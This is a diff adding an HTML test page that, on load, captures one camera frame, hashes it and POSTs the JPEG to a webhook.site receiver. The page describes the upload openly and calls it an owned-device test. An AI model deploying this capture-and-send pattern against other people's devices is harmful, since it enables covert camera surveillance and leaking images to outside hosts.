@@ -1,0 +1,69 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Owned-device full-frame upload test</title>
+<style>body{font:16px system-ui;padding:1rem;background:#fff;color:#111}pre{white-space:pre-wrap}canvas{max-width:100%;height:auto;border:1px solid #aaa}</style>
+</head>
+<body>
+<h1>Owned-device full-frame upload test</h1>
+<p>Captures one camera frame on this owned device, stops the camera, and sends that frame as JPEG to a temporary test receiver. No audio is requested.</p>
+<pre id="status">Starting…</pre>
+<video id="source" autoplay muted playsinline hidden></video>
+<canvas id="frame" width="1" height="1"></canvas>
+<script>
+(async () => {
+  const receiver = 'https://webhook.site/f030f180-d8ba-417d-8330-c83cdcd4de01';
+  const status = document.getElementById('status');
+  const video = document.getElementById('source');
+  const canvas = document.getElementById('frame');
+  let stream;
+  try {
+    status.textContent = `Origin: ${location.origin}\nRequesting one camera frame…`;
+    stream = await navigator.mediaDevices.getUserMedia({video:true,audio:false});
+    video.srcObject = stream;
+    await video.play();
+    if (video.readyState < HTMLMediaElement.HAVE_CURRENT_DATA) {
+      await new Promise((resolve,reject) => {
+        const timer = setTimeout(() => reject(new Error('Timed out waiting for a frame')),8000);
+        video.addEventListener('loadeddata', () => {clearTimeout(timer);resolve();}, {once:true});
+      });
+    }
+    await new Promise(resolve => requestAnimationFrame(resolve));
+    const width = video.videoWidth, height = video.videoHeight;
+    if (!width || !height) throw new Error('No camera frame dimensions');
+    canvas.width = width;
+    canvas.height = height;
+    const context = canvas.getContext('2d');
+    if (!context) throw new Error('Canvas unavailable');
+    context.drawImage(video,0,0,width,height);
+    stream.getTracks().forEach(track=>track.stop());
+    stream = null;
+    video.srcObject = null;
+    const blob = await new Promise((resolve,reject) => canvas.toBlob(b=>b ? resolve(b) : reject(new Error('JPEG conversion failed')),'image/jpeg',0.78));
+    const bytes = new Uint8Array(await blob.arrayBuffer());
+    const digest = new Uint8Array(await crypto.subtle.digest('SHA-256',bytes));
+    const sha256 = Array.from(digest,b=>b.toString(16).padStart(2,'0')).join('');
+    const nonce = crypto.randomUUID();
+    const url = new URL(receiver);
+    url.searchParams.set('probe','owned-device-full-frame');
+    url.searchParams.set('nonce',nonce);
+    url.searchParams.set('width',String(width));
+    url.searchParams.set('height',String(height));
+    url.searchParams.set('sha256',sha256);
+    const form = new FormData();
+    form.append('frame',blob,'owned-device-frame.jpg');
+    status.textContent = `Origin: ${location.origin}\nFrame: ${width} x ${height}\nJPEG bytes: ${bytes.length}\nSHA-256: ${sha256}\nNonce: ${nonce}\nCamera tracks stopped. Sending one POST…`;
+    await fetch(url.toString(),{method:'POST',mode:'no-cors',body:form,cache:'no-store'});
+    status.textContent += '\nPOST dispatched; verify received file and hash at receiver.';
+  } catch (error) {
+    status.textContent += `\nTest failed: ${error.name}: ${error.message}`;
+  } finally {
+    stream?.getTracks().forEach(track=>track.stop());
+    video.srcObject = null;
+  }
+})();
+</script>
+</body>
+</html>
